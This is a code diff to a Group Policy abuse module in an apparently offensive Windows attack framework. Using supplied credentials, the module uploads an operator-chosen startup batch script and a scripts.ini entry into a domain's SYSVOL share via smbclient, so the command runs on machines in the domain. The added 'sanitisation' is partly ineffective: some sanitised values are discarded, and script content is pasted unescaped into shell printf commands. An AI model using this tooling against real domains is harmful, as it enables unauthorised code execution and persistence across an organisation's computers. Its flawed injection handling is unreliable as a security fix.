@@ -64,6 +64,7 @@ from winxploit.core.module_result import (
     CheckResult,
     ModuleResult,
 )
+from winxploit.utils.locale import sanitize_command_arg
 
 logger = logging.getLogger(__name__)
 
@@ -360,6 +361,22 @@ class GPOAbuseModule(BaseModule):
         self._rhost = rhost
         self._domain = domain
 
+        # Sanitize user-supplied inputs to prevent shell injection
+        for opt_name, opt_val in [
+            ("DOMAIN", domain),
+            ("USERNAME", username),
+            ("GPO_NAME", gpo_name),
+            ("COMMAND", command),
+        ]:
+            if opt_val:
+                try:
+                    sanitize_command_arg(opt_val)
+                except ValueError as exc:
+                    return ModuleResult.failure(
+                        error=f"Invalid {opt_name} value: {exc}",
+                        output="",
+                    )
+
         output_lines.append("=" * 72)
         output_lines.append("  GPO Abuse Module")
         output_lines.append("=" * 72)
@@ -594,10 +611,12 @@ class GPOAbuseModule(BaseModule):
     async def _check_port(self, session: Any, host: str, port: int) -> bool:
         """Return ``True`` if *host*:*port* is reachable."""
         try:
+            # Sanitize host to prevent injection in PowerShell command
+            safe_host = sanitize_command_arg(host)
             stdout, _, rc = await self._exec(
                 session,
                 f"powershell -NoProfile -Command "
-                f"\"(Test-NetConnection -ComputerName {host} -Port {port} "
+                f"\"(Test-NetConnection -ComputerName '{safe_host}' -Port {int(port)} "
                 f"-WarningAction SilentlyContinue).TcpTestSucceeded\"",
             )
             return rc == 0 and stdout.strip().lower() == "true"
@@ -848,7 +867,7 @@ class GPOAbuseModule(BaseModule):
         """Deploy a startup script into the GPO."""
         script_name = f"wxp_{uuid.uuid4().hex[:8]}.bat"
         script_content = f"@echo off\n{command}\n"
-        _SCRIPTS_INI_ENTRY.format(
+        ini_content = _SCRIPTS_INI_ENTRY.format(
             script_name=script_name, parameters="",
         )
 
@@ -860,14 +879,24 @@ class GPOAbuseModule(BaseModule):
         auth_str = f"{domain}\\{username}%{password or ''}"
         share_path = sysvol_path.split("\\SYSVOL\\", 1)[-1] if "\\SYSVOL\\" in sysvol_path else ""
 
+        # Write the script via temporary file
+        local_script = f"/tmp/wxp_gpo_script_{uuid.uuid4().hex[:8]}.bat"
+        local_ini = f"/tmp/wxp_gpo_ini_{uuid.uuid4().hex[:8]}.ini"
+        await self._exec(session, f"printf '%s' '{script_content}' > '{local_script}'")
+        await self._exec(session, f"printf '%s' '{ini_content}' > '{local_ini}'")
+
         write_cmd = (
             f"smbclient //{rhost}/SYSVOL -U '{auth_str}' "
-            f"-c 'put /dev/stdin {share_path}/{_MACHINE_SCRIPTS_PATH}/{script_name}' "
-            f"<<< '{script_content}'"
+            f"-c 'mkdir {share_path}/{_MACHINE_SCRIPTS_PATH}; "
+            f"put {local_script} {share_path}/{_MACHINE_SCRIPTS_PATH}/{script_name}; "
+            f"put {local_ini} {share_path}/{_MACHINE_SCRIPTS_PATH}/scripts.ini'"
         )
         stdout, stderr, rc = await self._exec(session, write_cmd)
 
-        if rc == 0:
+        # Cleanup local temp files
+        await self._exec(session, f"rm -f '{local_script}' '{local_ini}'")
+
+        if rc == 0 or "putting" in stdout.lower():
             return {
                 "success": True,
                 "message": f"Startup script '{script_name}' deployed in GPO",
